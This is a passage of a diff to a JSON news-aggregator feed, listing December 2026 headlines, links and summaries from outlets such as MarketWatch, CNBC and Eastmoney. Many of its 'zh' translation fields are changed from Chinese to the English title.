    "total": 13,
    "items": [
     {
+     "title": "‘My wife thinks I’d be foolish to give him money’: My brother needs $2,000 to buy his kids Christmas gifts. Do I say yes?",
+     "link": "https://www.marketwatch.com/story/i-can-afford-it-my-brother-asked-me-for-2-000-to-buy-his-children-christmas-gifts-do-i-say-yes-1b8d78e5?mod=mw_rss_topstories",
+     "pubDate": "Sat, 19 Dec 2026 20:30:00 GMT",
+     "summary": "“He’s promised to pay me back in full by the end of March.”",
+     "source": "MarketWatch",
+     "zh": "‘My wife thinks I’d be foolish to give him money’: My brother needs $2,000 to buy his kids Christmas gifts. Do I say yes?"
+    },
+    {
+     "title": "I retired at 45 with $5 million and no debt. Why can I only justify splurging on business-class travel?",
+     "link": "https://www.marketwatch.com/story/i-cannot-get-my-head-around-spending-i-retired-at-45-with-5-million-and-no-kids-yet-i-only-splurge-on-business-class-flights-06fc8d3b?mod=mw_rss_topstories",
+     "pubDate": "Sat, 19 Dec 2026 20:15:00 GMT",
+     "summary": "“I cannot get my head around spending.”",
+     "source": "MarketWatch",
+     "zh": "I retired at 45 with $5 million and no debt. Why can I only justify splurging on business-class travel?"
+    },
+    {
+     "title": "My late mother promised me her $20,000 jewelry collection 10 years ago. Now my sister wants proof it’s mine.",
+     "link": "https://www.marketwatch.com/story/my-mother-left-me-her-jewelry-10-years-ago-my-sister-now-wants-proof-its-mine-how-can-i-fight-back-b8d83d04?mod=mw_rss_topstories",
+     "pubDate": "Sat, 19 Dec 2026 20:00:00 GMT",
+     "summary": "‘I left the jewelry box at my father’s house for personal reasons’",
+     "source": "MarketWatch",
+     "zh": "My late mother promised me her $20,000 jewelry collection 10 years ago. Now my sister wants proof it’s mine."
+    },
+    {
+     "title": "Why cybersecurity stocks are a ‘contra-AI trade’ built to win in almost any scenario, according to BofA",
+     "link": "https://www.marketwatch.com/story/why-cybersecurity-stocks-are-a-contra-ai-trade-built-to-win-in-almost-any-scenario-according-to-bofa-3e4ebaee?mod=mw_rss_topstories",
+     "pubDate": "Sat, 19 Dec 2026 19:31:00 GMT",
+     "summary": "“Demand holds whether AI spending accelerates, flattens or slows, because capable models stay in the hands of attackers,” an analyst says.",
+     "source": "MarketWatch",
+     "zh": "Why cybersecurity stocks are a ‘contra-AI trade’ built to win in almost any scenario, according to BofA"
+    },
+    {
+     "title": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?",
+     "link": "https://www.marketwatch.com/story/my-brother-is-broke-my-parents-are-selling-him-their-850-000-house-at-a-discount-am-i-selfish-to-object-463404b8?mod=mw_rss_topstories",
+     "pubDate": "Sat, 19 Dec 2026 19:31:00 GMT",
+     "summary": "“My father has diabetes, my mother has arthritis, and neither has long-term-care insurance.”",
+     "source": "MarketWatch",
+     "zh": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?"
+    },
+    {
+     "title": "儿童手表该做加法还是减法 《儿童手表安全技术要求》明年落地 AI功能受监管",
+     "link": "https://hk.eastmoney.com/news/11362,202612203959791848.html",
+     "pubDate": "Sun, 20 Dec 2026 02:50:07 +0800",
+     "summary": "从打电话、定位，到接入大模型、陪聊教题，儿童手表正衍生出越来越多AI功能。小天才、米兔、华为等品牌，纷纷把AI写进手表的功能菜单。功能越堆越多，家长的分歧也越来越大：有人觉得AI实用，有人则担心孩子沉迷。“不给孩子手机，现在倒好，天天捧着手表玩。” 明年1月1日，首部儿童手表强制性国家标准《儿童手表安全技术要求》和新修订的《广东省未成年人保护条例》将同日实施。一国标、一条例共同释放信号：AI功能不是想加就加，手表的安全底线与课堂边界正在被重新划定。 市场 越来越多儿童手表加入“AI功能” 如今，AI能力已不再是电脑和手机的专属，越来越多儿童手表也加入各色AI功能。今年5月上市的小天才旗舰电话手",
+     "source": "东方财富股票",
+     "zh": "儿童手表该做加法还是减法 《儿童手表安全技术要求》明年落地 AI功能受监管"
+    },
+    {
+     "title": "俄副外长：俄愿在条件成熟时参加下轮俄美乌三方谈判",
+     "link": "https://finance.eastmoney.com/news/1351,202612203959793022.html",
+     "pubDate": "Sun, 20 Dec 2026 02:30:38 +0800",
+     "summary": "当地时间12月19日，俄罗斯外交部官网刊登副外长加卢津接受专访的文章。加卢津表示， 俄方愿意在条件成熟时参加下一轮乌克兰问题俄美 乌三方谈判。 他表示，此类会晤已取得实际成效，尤其是在人道主义方面，但现在讨论会谈时间和地点还为时尚早。 加卢津表示，此前俄美乌三方谈判时，欧洲方面以各种借口试图插手，但未能提出任何建设性建议。加卢津表示，俄方并未拒绝与欧洲对话，也未对整个欧洲关闭大门。 俄副外长：若立陶宛关闭边境俄将立即作出反应 在回答有关俄罗斯与白俄罗斯如何评估立陶宛关闭边境的可能性、加里宁格勒过境运输是否面临现实威胁的相关提问时，加卢津表示，俄方密切关注立陶宛旨在通过阻碍正常货运和客运流来恶化",
+     "source": "东方财富股票",
+     "zh": "俄副外长：俄愿在条件成熟时参加下轮俄美乌三方谈判"
+    },
+    {
+     "title": "蓝箭航天旗下蓝塔光传增资至2.42亿元 IDG、红杉等18家机构进场",
+     "link": "https://finance.eastmoney.com/news/1355,202612203959792259.html",
+     "pubDate": "Sun, 20 Dec 2026 02:10:10 +0800",
+     "summary": "投资机构的押注，正从火箭端向卫星载荷端延伸。 工商登记信息显示，北京蓝塔光传智能科技有限公司（下称“蓝塔光传”）于12月14日完成工商变更， 注册资本由1.61亿元增至约2.42亿元 ，新增注册资本约8082.29万元，新增股东18家。 新增股东背后涉及 IDG资本、华创资本、红杉中国 、砺思资本、朗玛峰 创投 、高榕 创投 、西安国资及明势资本等机构，风电上市公司 金风科技 亦被列入相关投资方。本轮融资金额及投后估值均未披露。 变更完成后，蓝箭航天空间科技股份有限公司（下称“蓝箭航天”）对蓝塔光传 持股约20.68%，仍为第一大股东 。 蓝塔光传成立于2025年4月，是蓝箭航天旗下控股子公司",
+     "source": "东方财富股票",
+     "zh": "蓝箭航天旗下蓝塔光传增资至2.42亿元 IDG、红杉等18家机构进场"
+    },
+    {
+     "title": "乌方称袭击俄罗斯南部一处炼油厂",
+     "link": "https://finance.eastmoney.com/news/1351,202612203959792915.html",
+     "pubDate": "Sun, 20 Dec 2026 01:50:59 +0800",
+     "summary": "乌克兰武装部队总参谋部19日在社交媒体发文说，18日晚至19日凌晨，乌军袭击了位于俄罗斯克拉斯诺达尔边疆区的伊利斯基炼油厂。 乌军总参谋部称，过去一夜，伊利斯基炼油厂所在的谢韦尔斯基区发生多起爆炸和火灾。该炼油厂是俄南部最大的炼油厂之一，每年加工石油约660万吨，为俄罗斯军队供应燃料。 此外，过去一夜，乌军还袭击了克拉斯诺达尔边疆区滨海阿赫塔尔斯克市一处 无人机 港。 （文章来源：新华社）",
+     "source": "东方财富股票",
+     "zh": "乌方称袭击俄罗斯南部一处炼油厂"
+    },
+    {
+     "title": "零元接手、连亏两年、今年未录收入，东易日盛这份算力大礼值不值",
+     "link": "https://finance.eastmoney.com/news/11215,202612203959792861.html",
+     "pubDate": "Sun, 20 Dec 2026 01:37:25 +0800",
+     "summary": "源自：企业公告 从 零元受让股权 ，到 2000万元现金落账 ，再到 7000万元增资 。一家前三季度亏损近5000万元的家装公司，正在控股股东的资产腾挪中切换赛道。 12月14日晚间， 东易日盛 家居装饰集团股份有限公司（002713.SZ，下称“ 东易日盛 ”）接连披露两份公告。 一份宣告控股股东华著科技（集团）有限公司（下称华著集团）捐赠的北京华著智算科技有限公司（下称华著智算）85%股权已完成交割与工商变更，2000万元现金捐赠款同步到账，这笔零对价关联交易全部落定。 另一份则显示， 东易日盛 拟以自有资金7000万元向华著智算增资，持股比例由85%升至94.49%，尚待股东大会审议。",
+     "source": "东方财富股票",
+     "zh": "零元接手、连亏两年、今年未录收入，东易日盛这份算力大礼值不值"
+    },
+    {
+     "title": "以军空袭加沙地带南部 致至少3人死亡",
+     "link": "https://finance.eastmoney.com/news/1351,202612203959792422.html",
+     "pubDate": "Sun, 20 Dec 2026 01:30:47 +0800",
+     "summary": "据加沙地带医疗部门当地时间19日消息，以色列军队当天傍晚空袭加沙地带南部汗尤尼斯马瓦西地区，造成至少3名巴勒斯坦人死亡、另有多人受伤。 以色列方面对此暂无回应。 （文章来源：央视新闻）",
+     "source": "东方财富股票",
+     "zh": "以军空袭加沙地带南部 致至少3人死亡"
+    },
+    {
      "title": "Real estate stocks rise alongside broader markets; 2027 may hold positive surprises",
      "link": "https://seekingalpha.com/news/4684761-real-estate-stocks-rise-alongside-broader-markets-2027-may-hold-positive-surprises?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
      "pubDate": "Sat, 19 Dec 2026 12:00:32 -0500",
@@ -2262,7 +2350,7 @@
      "pubDate": "Sat, 19 Dec 2026 11:07:54 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Hims & Hers 将 Novo 的 Glemway 添加为新的减肥选择"
+     "zh": "Hims & Hers adds Novo's Glemway as new weight loss option"
     },
     {
      "title": "Insider trades: Walt Disney, Adobe, Costco among notable names",
@@ -2289,14 +2377,6 @@
      "zh": "Battle of the bots: SpaceX's Grok Bot wins early AI agent ranking over Meta's Muse"
     },
     {
-     "title": "‘My wife thinks I’d be foolish to give him money’: My brother needs $2,000 to buy his kids Christmas gifts. Do I say yes?",
-     "link": "https://www.marketwatch.com/story/i-can-afford-it-my-brother-asked-me-for-2-000-to-buy-his-children-christmas-gifts-do-i-say-yes-1b8d78e5?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 15:30:00 GMT",
-     "summary": "“He’s promised to pay me back in full by the end of March.”",
-     "source": "MarketWatch",
-     "zh": "‘My wife thinks I’d be foolish to give him money’: My brother needs $2,000 to buy his kids Christmas gifts. Do I say yes?"
-    },
-    {
      "title": "FAA looking at greater AI role for air traffic control: report",
      "link": "https://seekingalpha.com/news/4684844-faa-looking-greater-ai-role-air-traffic-control?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
      "pubDate": "Sat, 19 Dec 2026 10:26:23 -0500",
@@ -2305,36 +2385,12 @@
      "zh": "FAA looking at greater AI role for air traffic control: report"
     },
     {
-     "title": "Wired headphones and digital cameras are topping wish lists again. Why the retro tech comeback is just beginning.",
+     "title": "Wired headphones and digital cameras are topping wish lists again. Why the ‘retro tech’ comeback is just beginning.",
      "link": "https://www.marketwatch.com/story/wired-headphones-and-digital-cameras-are-topping-wish-lists-again-why-the-retro-tech-comeback-is-just-beginning-5d2bd736?mod=mw_rss_topstories",
      "pubDate": "Sat, 19 Dec 2026 15:13:00 GMT",
      "summary": "78% of Gen Z shoppers want nostalgic, screen-free gifts this holiday. Here’s why we’re returning to retro devices and analog everything.",
      "source": "MarketWatch",
-     "zh": "有线耳机和数码相机再次成为愿望清单的首位。为什么复古科技的卷土重来才刚刚开始。"
-    },
-    {
-     "title": "‘I’m so stressed’: My wife wants to buy a $450,000 home, but we have three children and only $80,000 in cash. Who’s right?",
-     "link": "https://www.marketwatch.com/story/im-so-stressed-my-wife-wants-to-buy-a-450-000-home-but-we-have-three-children-and-only-80-000-in-cash-whos-right-1efa0ef6?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 15:00:00 GMT",
-     "summary": "“She makes $40,000 a year, and I make close to $150,000.”",
-     "source": "MarketWatch",
-     "zh": "‘I’m so stressed’: My wife wants to buy a $450,000 home, but we have three children and only $80,000 in cash. Who’s right?"
-    },
-    {
-     "title": "I retired at 45 with $5 million and no debt. Why can I only justify splurging on business-class travel?",
-     "link": "https://www.marketwatch.com/story/i-cannot-get-my-head-around-spending-i-retired-at-45-with-5-million-and-no-kids-yet-i-only-splurge-on-business-class-flights-06fc8d3b?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 15:00:00 GMT",
-     "summary": "“I cannot get my head around spending.”",
-     "source": "MarketWatch",
-     "zh": "I retired at 45 with $5 million and no debt. Why can I only justify splurging on business-class travel?"
-    },
-    {
-     "title": "Buy-now-pay-later is a ‘slippery slope’ for teens learning to use money",
-     "link": "https://www.marketwatch.com/story/buy-now-pay-later-is-a-slippery-slope-for-teens-learning-to-use-money-f8f56c24?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 15:00:00 GMT",
-     "summary": "How to prepare your kids for those pervasive consumer installment loans.",
-     "source": "MarketWatch",
-     "zh": "Buy-now-pay-later is a ‘slippery slope’ for teens learning to use money"
+     "zh": "Wired headphones and digital cameras are topping wish lists again. Why the ‘retro tech’ comeback is just beginning."
     },
     {
      "title": "Congress could take another crack at improving the U.S. retirement savings system via &apos;Secure 3.0.&apos; Here’s what may be on the table",
@@ -2342,15 +2398,7 @@
      "pubDate": "Sat, 19 Dec 2026 14:30:01 GMT",
      "summary": "Congress could revisit retirement savings in its next session, with proposals on plan access, auto-IRAs, rollovers and emergency savings, among others.",
      "source": "CNBC",
-     "zh": "国会可以通过“安全 3.0”再次尝试改善美国退休储蓄体系。以下是可能摆在桌面上的内容"
-    },
-    {
-     "title": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?",
-     "link": "https://www.marketwatch.com/story/this-keeps-me-awake-at-night-could-rogue-ai-agents-empty-my-bank-account-and-life-savings-814bf053?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 14:30:00 GMT",
-     "summary": "“I’m referring to banks and other institutions being cyber attacked.”",
-     "source": "MarketWatch",
-     "zh": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?"
+     "zh": "Congress could take another crack at improving the U.S. retirement savings system via &apos;Secure 3.0.&apos; Here’s what may be on the table"
     },
     {
      "title": "Vance and Rubio pivot away from Trump as 2028 shadow campaign heats up",
@@ -2377,6 +2425,14 @@
      "zh": "Democrats disagree on how urgently to pursue key issues like Medicare for All, CNBC survey finds"
     },
     {
+     "title": "12月19日晚间央视新闻联播要闻集锦",
+     "link": "https://finance.eastmoney.com/news/1345,202612193959776573.html",
+     "pubDate": "Sat, 19 Dec 2026 20:41:26 +0800",
+     "summary": "今日摘要 习近平总书记对做好“三农”工作作出的重要指示引发热烈反响，广大干部群众表示，总书记的重要指示为做好“三农”工作提供了重要遵循，要认真学习领会、坚决贯彻落实，以实际行动为农业农村现代化建设贡献力量。 李强主持召开国务院常务会议。 赵乐际对印度尼西亚进行正式友好访问。 我国7400多万亩高标准农田建设任务加快推进。 今年以来，一系列支持政策加速落地，持续激活住房消费潜力。 【党旗在基层一线高高飘扬】今天来看，供电部门组成党员突击队，深入大别山区抗雪保电。 大批日本民众在东京集会，抗议日本政府修订“安保三文件”，加速“再军事化”。 内容速览 不断推动农业农村现代化迈出坚实步伐——习近平总书",
+     "source": "东方财富资讯",
+     "zh": "12月19日晚间央视新闻联播要闻集锦"
+    },
+    {
      "title": "XT-6之外，萨洛蒙下一阶段增长靠什么？",
      "link": "http://www.eeo.com.cn/2026/1219/1132810.shtml",
      "pubDate": "Sat, 19 Dec 2026 20:10:00 +0800",
@@ -2390,7 +2446,7 @@
      "pubDate": "Sat, 19 Dec 2026 12:00:01 GMT",
      "summary": "Wall Street analysts say the Disney flywheel and increased engagement will fuel revenue tied to popular franchises, but ultimately content remains the engine.",
      "source": "CNBC",
-     "zh": "《复仇者联盟：世界末日》将首席执行官乔什·达马罗的“同一个迪士尼”战略作为重点"
+     "zh": "&apos;Avengers: Doomsday&apos; puts CEO Josh D&apos;Amaro&apos;s &apos;One Disney&apos; strategy in focus"
     },
     {
      "title": "谷歌DeepMind团队负责人突然辞职，“AI模型越来越善于欺骗”，迫切需要放慢开发并加快安全研究",
@@ -2425,68 +2481,12 @@
      "zh": "美民主党，拟在新一届国会优先推动AI监管立法"
     },
     {
-     "title": "美国住房短缺是个伪命题？两年盖出了够745万人住的房子，人口只增162万",
-     "link": "https://wallstreetcn.com/articles/3788511",
-     "pubDate": "Sat, 19 Dec 2026 19:09:22 +0800",
-     "summary": "美国房地产行业多年来一直宣称“住房短缺”，但这一说法正面临一组数字的反驳：2025至2026两年间，美国住房存量净增近300万套，按平均每套2.5人计算，足以容纳约745万人；而同期美国人口只增加了162万。 美国人口普查局12月17日公布的估计显示，截至2026年7月1日的12个月里，美国人口仅增长0.15%，即50.79万人，至3.4229亿人；净国际移民（迁入人数减迁出人数）数十年来首次转负，为-2.8万人。 人口增长接近停滞的同时，供应仍在快速累积：2027年美国住房存量预计再增约140万套，而人口预计只增18.2万人。 Wolf Street创始人Wolf Richter在最新文章中",
-     "source": "华尔街见闻",
-     "zh": "美国住房短缺是个伪命题？两年盖出了够745万人住的房子，人口只增162万"
-    },
-    {
-     "title": "Iran stand-off threatens to derail US defence bill for first time in 65 years",
-     "link": "https://www.ft.com/content/b008e5bd-df29-46ec-962d-5b5c22b5ca2b?syn-25a6b1a6=1",
-     "pubDate": "Sat, 19 Dec 2026 11:00:00 GMT",
-     "summary": "Lawmakers are deadlocked over Democrats’ push to curtail Donald Trump’s military action against the Islamic republic",
-     "source": "Financial Times",
-     "zh": "Iran stand-off threatens to derail US defence bill for first time in 65 years"
-    },
-    {
-     "title": "匹克球三年进击",
-     "link": "http://www.eeo.com.cn/2026/1219/1132729.shtml",
-     "pubDate": "Sat, 19 Dec 2026 18:18:46 +0800",
-     "summary": "网球在中国发展数十年，核心运动人数不过数百万量级。匹克球用三年时间走完许多运动项目十年才走完的路：这项新兴运动为何成长得这么快？从民间自发热度到体系化、赛事化运营，这中间又发生了什么？",
-     "source": "经济观察网",
-     "zh": "匹克球三年进击"
-    },
-    {
-     "title": "历史8轮复盘：A股市场底还有多远？",
-     "link": "https://wallstreetcn.com/articles/3788510",
-     "pubDate": "Sat, 19 Dec 2026 18:16:48 +0800",
-     "summary": "A股政策底已经成共识，市场底还有多远？ 招商证券策略团队（李昊阳、陈星宇）的最新专题报告系统复盘了2005年以来万得全A的八次市场底部。报告的核心判断是： 本轮调整的跌幅与时间均已走完历史中位数约七成，交易降温、主线超跌与宽基ETF承接等信号陆续兑现，市场已进入底部区域的下沿；但估值消化与持仓结构改善仍待推进，修复的持续性最终取决于政策与盈利能否接续。 本轮万得全A自2026年5月13日的高点起，至11月18日累计下跌25.8%，历时128个交易日，日均跌幅0.20%，按下跌节奏属中速型。招商证券以“前期跌幅与后期反弹均超过25%”为识别标准，2005年以来共识别出八次市场底部， 本轮跌幅已越",
-     "source": "华尔街见闻",
-     "zh": "历史8轮复盘：A股市场底还有多远？"
-    },
-    {
-     "title": "华尔街旧交易法则集体失灵！逢低买入股票、追科技不赚钱，黄金、美债避险也失灵了",
-     "link": "https://wallstreetcn.com/articles/3788509",
-     "pubDate": "Sat, 19 Dec 2026 18:03:12 +0800",
-     "summary": "华尔街正以一波强劲反弹为动荡的一周收尾，但这并没有消除笼罩2027年前景的疑问：在一个旧规则接连失效的市场里，收益该从哪里来。 本周美股先连续两个交易日下跌，随后三个交易日反弹，创2025年4月以来最佳三日表现。甲骨文与美光的财报给AI交易发出相互矛盾的信号；黏性通胀数据强化了美联储进一步加息的理由，消费者信心跳升则指向对经济前景的乐观。 全年来看，标普500指数上涨近7%，为四年来最弱的年度涨幅，仅为前三年增速的三分之一，而且全靠本周尾段的反弹。据彭博报道，创纪录的2万亿美元资金涌入美国交易所交易基金，但投资者在多数市场承担风险所获得的回报却在萎缩：债券录得亏损，黄金下跌16%，创下十多年来",
-     "source": "华尔街见闻",
-     "zh": "华尔街旧交易法则集体失灵！逢低买入股票、追科技不赚钱，黄金、美债避险也失灵了"
-    },
-    {
-     "title": "Countries are racing to build small nuclear reactors. They disagree on who should pay",
-     "link": "https://www.cnbc.com/2026/12/19/small-modular-reactor-nuclear-funding-smr-rolls-royce-sge.html",
-     "pubDate": "Sat, 19 Dec 2026 06:00:01 GMT",
-     "summary": "Nuclear is back in fashion — and governments are turning to cheaper, quicker small modular reactors.",
-     "source": "CNBC",
-     "zh": "Countries are racing to build small nuclear reactors. They disagree on who should pay"
-    },
-    {
-     "title": "Santa Claude is coming to town. No more checking it twice",
-     "link": "https://www.ft.com/content/7b1ee53f-9ab6-4ac1-a88d-46a024da71a3?syn-25a6b1a6=1",
-     "pubDate": "Sat, 19 Dec 2026 05:00:41 GMT",
-     "summary": "The end of having to fill in online forms is AI’s greatest gift to us",
-     "source": "Financial Times",
-     "zh": "Santa Claude is coming to town. No more checking it twice"
-    },
-    {
-     "title": "Be a Buffett of ideas",
-     "link": "https://www.ft.com/content/a6e21723-1d79-45e6-90d9-bf56e62b7efb?syn-25a6b1a6=1",
-     "pubDate": "Sat, 19 Dec 2026 05:00:30 GMT",
-     "summary": "Contempt for novelty is even more important in intellectual life than in investment",
-     "source": "Financial Times",
-     "zh": "成为创意巴菲特"
+     "title": "泡泡玛特美国首家旗舰店来了！段永平现身 此前曾多次加仓其股票",
+     "link": "https://finance.eastmoney.com/news/1345,202612193959767468.html",
+     "pubDate": "Sat, 19 Dec 2026 19:13:44 +0800",
+     "summary": "当地时间12月18日， 泡泡玛特 第五大道旗舰店在美国纽约正式开业，这也是在美首家旗舰店。知名投资人段永平现身开业现场，与 泡泡玛特 创始人王宁共同参与剪彩仪式。截至目前， 泡泡玛特 已在美国开设超过100家门店，并将在明年继续加强品牌在美洲市场的影响力。 泡泡玛特供图 作为持续看好泡泡玛特的投资人，段永平年内多次加仓，并数度发表相关看多观点。 据港交所披露，今年5月25日，段永平 举牌 泡泡玛特，通过旗下H&H以约150港元/股买入982.32万股，持股比例升至5%以上；此后继续增持，9月1日增持100万股后比例由7.94%升至8.01%，持股约1.067亿股，为仅次于创始人王宁的第二大权益",
+     "source": "东方财富资讯",
+     "zh": "泡泡玛特美国首家旗舰店来了！段永平现身 此前曾多次加仓其股票"
     }
    ]
   },
@@ -2542,7 +2542,7 @@
      "pubDate": "Fri, 18 Dec 2026 19:00:00 +0000",
      "summary": "New research shows that trees around the globe have dialed up photosynthesis in reaction to rising atmospheric carbon dioxide levels, but it's unclear how long they can keep thriving.",
      "source": "Live Science",
-     "zh": "森林可能正在适应大气中二氧化碳含量的上升——这是一件好事"
+     "zh": "Forests may be adapting to rising levels of CO2 in the atmosphere — and that's a good thing"
     },
     {
      "title": "Quantum magnetic sensor enables navigation in GPS-denied environments",
@@ -2558,7 +2558,7 @@
      "pubDate": "Fri, 18 Dec 2026 18:22:53 +0000",
      "summary": "The Live Science app is free to download, so give it a try now!",
      "source": "Live Science",
-     "zh": "使用我们的新应用程序随时随地获取您最喜欢的实时科学故事"
+     "zh": "Get your favorite Live Science stories on the go with our new app"
     },
     {
      "title": "White-tailed deer could help Rudolph pull Santa’s sleigh",
@@ -2566,7 +2566,7 @@
      "pubDate": "Fri, 18 Dec 2026 17:15:03 +0000",
      "summary": "Like Rudolph’s red nose, the tails and some glands of white-tailed deer glow. But only under ultraviolet light.",
      "source": "Science News",
-     "zh": "白尾鹿可以帮助鲁道夫拉圣诞老人的雪橇"
+     "zh": "White-tailed deer could help Rudolph pull Santa’s sleigh"
     },
     {
      "title": "Harvard professor claims mysterious spheres on ocean floor are of interstellar origin — but others aren't convinced",
@@ -2598,7 +2598,7 @@
      "pubDate": "Fri, 18 Dec 2026 16:00:00 +0000",
      "summary": "The astronomer, gone 30 years, championed science as a way of thinking.",
      "source": "Science News",
-     "zh": "今天我们真的可以利用卡尔·萨根"
+     "zh": "We could really use Carl Sagan today"
     },
     {
      "title": "Why Does Nature Rhyme?",
@@ -2622,7 +2622,7 @@
      "pubDate": "Fri, 18 Dec 2026 08:09:37 EST",
      "summary": "Losing weight too quickly could mean sacrificing more than just unwanted fat. Researchers discovered that protein accounted for more than twice the proportion of early weight loss in men following a severely calorie-restricted diet compared with a more moderate diet. This loss could affect skeletal ",
      "source": "ScienceDaily",
-     "zh": "科学家揭示减肥过快的隐性成本"
+     "zh": "Scientists reveal the hidden cost of losing weight too quickly"
     },
     {
      "title": "Engineers create revolutionary new sound technology that could transform music",
@@ -2638,7 +2638,7 @@
      "pubDate": "Thu, 17 Dec 2026 16:55:00 -0500",
      "summary": "Findings pave way to clinical testing of a potential treatment for Phelan-McDermid syndrome, a rare condition that can cause intellectual disability and significant behavioral challenges.",
      "source": "MIT News",
-     "zh": "麻省理工学院神经科学家开发的基因疗法有望治疗罕见的神经发育障碍"
+     "zh": "Gene therapy developed by MIT neuroscientists shows promise for rare neurodevelopment disorder"
     },
     {
      "title": "To adapt an AI model to a small device, keep its training notes concise",
@@ -2646,7 +2646,7 @@
      "pubDate": "Thu, 17 Dec 2026 16:00:00 -0500",
      "summary": "AI models tend to write out all their calculations during training, but a new method helps them summarize those calculations, saving memory on hardware with limited computing power.",
      "source": "MIT News",
-     "zh": "为了使人工智能模型适应小型设备，请保持其训练笔记简洁"
+     "zh": "To adapt an AI model to a small device, keep its training notes concise"
     },
     {
      "title": "Celebrate the holidays with this nanoscale Christmas tree",
@@ -2662,7 +2662,7 @@
      "pubDate": "Thu, 17 Dec 2026 16:00:00 +0000",
      "summary": "At NeurIPS, researchers weighed what AI could do for science and what its growing capabilities might mean for the people who do it.",
      "source": "Science News",
-     "zh": "一次大型人工智能会议上，兴奋与职业焦虑交织在一起"
+     "zh": "Excitement and career anxiety were mixed at a major AI conference"
     },
     {
      "title": "For a galactic getaway, build a stellar engine",
@@ -2678,7 +2678,7 @@
      "pubDate": "Thu, 17 Dec 2026 13:00:01 +0000",
      "summary": "Company is working on device to treat Parkinson’s with living brain cells, electronic components.",
      "source": "Ars Technica Science",
-     "zh": "科学公司正在制造“活体”大脑植入物"
+     "zh": "Science Corp. is making a \"living\" brain implant"
     },
     {
      "title": "Scientists discover a strange Arctic microbe that eats like an animal and captures carbon like a plant",
@@ -2686,7 +2686,7 @@
      "pubDate": "Thu, 17 Dec 2026 07:15:25 EST",
      "summary": "A newly identified Arctic bacterium appears to have an extraordinary survival strategy that combines characteristics of both plants and animals. Genetic evidence suggests it uses acetone to incorporate carbon dioxide into its metabolism while harvesting energy from sunlight. This unusual combination",
      "source": "ScienceDaily",
-     "zh": "科学家发现一种奇怪的北极微生物，它像动物一样进食，像植物一样捕获碳"
+     "zh": "Scientists discover a strange Arctic microbe that eats like an animal and captures carbon like a plant"
     },
     {
      "title": "Ancient “penis worms” hold genetic secrets from the dawn of animal life",
@@ -2710,7 +2710,7 @@
      "pubDate": "Thu, 17 Dec 2026 00:00:00 -0500",
      "summary": "MIT Media Lab researchers use robotic electrospinning to turn algae-derived nanofibers into ultralight building membranes.",
      "source": "MIT News",
-     "zh": "从废物到墙壁：用海藻种植建筑物"
+     "zh": "From waste to walls: Growing buildings out of seaweed"
     },
     {
      "title": "A new superconductor works near zero degrees Celsius",
@@ -2718,7 +2718,7 @@
      "pubDate": "Wed, 16 Dec 2026 16:00:00 +0000",
      "summary": "A material made of lanthanum, scandium and hydrogen is superconducting at record-high temperatures, three teams report.",
      "source": "Science News",
-     "zh": "一种新型超导体在接近零摄氏度的温度下工作"
+     "zh": "A new superconductor works near zero degrees Celsius"
     },
     {
      "title": "These Asteroids Are Spinning So Fast, They Should Self-Destruct. Why Don’t They?",
